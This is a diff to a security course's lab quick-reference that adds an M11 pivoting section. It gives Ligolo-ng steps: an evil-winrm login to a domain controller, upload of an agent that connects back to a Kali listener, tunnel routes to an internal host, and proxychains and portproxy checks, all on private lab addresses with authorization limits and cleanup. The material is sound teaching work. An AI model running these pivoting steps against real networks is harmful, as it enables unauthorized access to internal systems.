@@ -8,8 +8,8 @@ owner: course-owner
 audience:
 - student
 export: include
-last_reviewed: '2026-08-05'
-tags: []
+last_reviewed: '2026-08-07'
+tags: [active-directory, lab-03, quick-reference, pivoting]
 lab: LAB-03
 modules:
 - M06
@@ -48,6 +48,15 @@ Optional `/etc/hosts` fallback:
 10.10.10.10 hermanos-dc hermanos-dc.lospollos.local lospollos.local
 10.10.10.20 heisenberg heisenberg.lospollos.local
 10.10.10.30 capncook capncook.lospollos.local
+```
+
+M11 internal-only target, introduced only when instructed:
+
+```text
+hermanos-dc M11-side address: 172.16.0.13/24
+Debian M11 target:            172.16.0.1/24
+Health endpoint:              http://172.16.0.1/health.txt
+Expected response:            CODEC-M11-PIVOT-TARGET:OK
 ```
 
 ## 1. Initial Checks
@@ -557,7 +566,208 @@ M09 evidence table:
 | Silver ticket demo/optional |  | `<PLACEHOLDER - SPN>` |  |  |  |
 | Controlled validation |  | `hermanos-dc` SMB/CIFS |  |  | Stop after proof |
 
-## 15. Common Mistakes
+
+## 15. M11 Pivoting and Persistence Reference
+
+> [!danger] M11 boundary
+> Use these commands only when the instructor explicitly authorizes the M11 activity. The approved target is the M11 Debian health page. Do not expand into broad scanning, lateral movement, credential dumping, AD CS reuse, relay, data exfiltration, stealth, evasion, or persistence beyond the instructor-directed demonstration.
+
+### M11 topology check
+
+```bash
+export KALI_LAB_IP="10.10.10.1"
+export DC_IP="10.10.10.10"
+export M11_TARGET="172.16.0.1"
+export M11_URL="http://172.16.0.1/health.txt"
+
+ping -c 2 "$DC_IP"
+curl -m 5 -v "$M11_URL"
+```
+
+Expected pre-pivot interpretation:
+
+```text
+10.10.10.10 responds.
+172.16.0.1 does not return the health page from Kali before the pivot.
+```
+
+### Ligolo-ng required student practical
+
+Prepare the working directory:
+
+```bash
+mkdir -p ~/codec-m11-ligolo
+cd ~/codec-m11-ligolo
+command -v ligolo-proxy
+AGENT_SRC=$(find /usr -iname '*ligolo*agent*windows*amd64*.exe' 2>/dev/null | head -n 1)
+cp "$AGENT_SRC" ./ligolo-agent.exe
+ls -lh ./ligolo-agent.exe
+```
+
+Start Ligolo proxy on Kali Terminal 1:
+
+```bash
+cd ~/codec-m11-ligolo
+sudo ligolo-proxy -selfcert -laddr 0.0.0.0:11601
+```
+
+Inside the Ligolo console, get the current fingerprint:
+
+```text
+certificate_fingerprint
+```
+
+Open Kali Terminal 2 and connect to the approved pivot host using the instructor-provided credential:
+
+```bash
+cd ~/codec-m11-ligolo
+evil-winrm -i "$DC_IP" -u '<APPROVED_USER>' -p '<APPROVED_PASSWORD>'
+```
+
+Inside Evil-WinRM on `hermanos-dc`:
+
+```powershell
+New-Item -ItemType Directory -Force -Path C:\ProgramData\CODEC-M11
+Set-Location C:\ProgramData\CODEC-M11
+upload ligolo-agent.exe C:\ProgramData\CODEC-M11\ligolo-agent.exe
+Get-ChildItem C:\ProgramData\CODEC-M11
+Test-NetConnection 10.10.10.1 -Port 11601
+```
+
+Start the agent with the current fingerprint:
+
+```powershell
+$Kali = "10.10.10.1"
+$Fingerprint = "<CURRENT_LIGOLO_CERTIFICATE_FINGERPRINT>"
+C:\ProgramData\CODEC-M11\ligolo-agent.exe -connect "${Kali}:11601" -accept-fingerprint $Fingerprint
+```
+
+Return to the Ligolo console:
+
+```text
+session
+ifconfig
+ifcreate --name ligolo
+add_route --name ligolo --route 172.16.0.1/32
+iflist
+tunnel_start --tun ligolo
+tunnel_list
+```
+
+Expected tunnel condition:
+
+```text
+INTERFACE = ligolo
+STATUS    = Online
+```
+
+Do not add these routes:
+
+```text
+10.10.10.0/24
+10.10.10.10/24
+```
+
+On Kali Terminal 3:
+
+```bash
+sudo ip route replace 172.16.0.1/32 dev ligolo
+ip route get 172.16.0.1
+curl -4 --http1.1 --no-keepalive -m 10 -v http://172.16.0.1/health.txt
+```
+
+Successful evidence must show:
+
+```text
+172.16.0.1 dev ligolo ...
+CODEC-M11-PIVOT-TARGET:OK
+```
+
+Capture evidence:
+
+```bash
+mkdir -p ~/codec-m11-ligolo/evidence
+{
+  echo "=== Date ==="
+  date
+  echo
+  echo "=== Route to M11 target ==="
+  ip route get 172.16.0.1
+  echo
+  echo "=== Ligolo validation ==="
+  curl -4 --http1.1 --no-keepalive -m 10 -s http://172.16.0.1/health.txt
+} | tee ~/codec-m11-ligolo/evidence/m11-ligolo-pivot-evidence.txt
+```
+
+Cleanup:
+
+```bash
+sudo ip route del 172.16.0.1/32 dev ligolo 2>/dev/null || true
+sudo ip link delete ligolo 2>/dev/null || true
+```
+
+On `hermanos-dc`, stop the agent session and remove the staged agent if directed:
+
+```powershell
+Remove-Item -Force C:\ProgramData\CODEC-M11\ligolo-agent.exe -ErrorAction SilentlyContinue
+```
+
+### Proxychains instructor quick demo interpretation
+
+Proxychains is per-tool TCP proxying, not route-based pivoting. The authoritative validation is curl through the approved SOCKS path:
+
+```bash
+proxychains4 -f ./proxychains-m11.conf curl -4 --http1.1 --no-keepalive -m 10 -v "http://172.16.0.1/health.txt"
+```
+
+Expected proof:
+
+```text
+CODEC-M11-PIVOT-TARGET:OK
+```
+
+Do not use Nmap-through-proxychains output as assessed proof.
+
+### Portproxy instructor quick demo interpretation
+
+Portproxy is single-service forwarding:
+
+```text
+Kali -> 10.10.10.10:8081 -> 172.16.0.1:80
+```
+
+Approved validation pattern:
+
+```bash
+curl -4 --http1.1 --no-keepalive -m 10 -v http://10.10.10.10:8081/health.txt
+```
+
+Expected proof:
+
+```text
+CODEC-M11-PIVOT-TARGET:OK
+```
+
+The browser or curl URL points at the DC listener, but the actual target service is still the Debian M11 target behind the forward.
+
+### Persistence-awareness demonstration
+
+Persistence is instructor-directed only. Students do not write scripts, modify scripts, create users, modify privileged group membership, create scheduled tasks, create registry entries, or reuse the demonstration to regain access.
+
+Record only:
+
+```text
+Demo category
+Host
+Visible indicator
+Observed interruption
+Observed behavior
+Cleanup or LAB-03 retirement state
+Non-expansion statement
+```
+
+
+## 16. Common Mistakes
 
 - Using NetBIOS where FQDN is required, or vice versa.
 - Querying AD before DNS works.
@@ -569,7 +779,7 @@ M09 evidence table:
 - Reporting relationships without evidence.
 - Modifying the environment before documenting it.
 
-## 16. Completion
+## 17. Completion
 
 - [ ] Domain and DNS identified.
 - [ ] All hosts scanned.
@@ -585,3 +795,4 @@ M09 evidence table:
 - [ ] No unintended change left behind.
 
 - [ ] M09 evidence and M10 handoff completed where authorized.
+- [ ] M11 pivot evidence, cleanup, and LAB-03 final-state note completed where authorized.
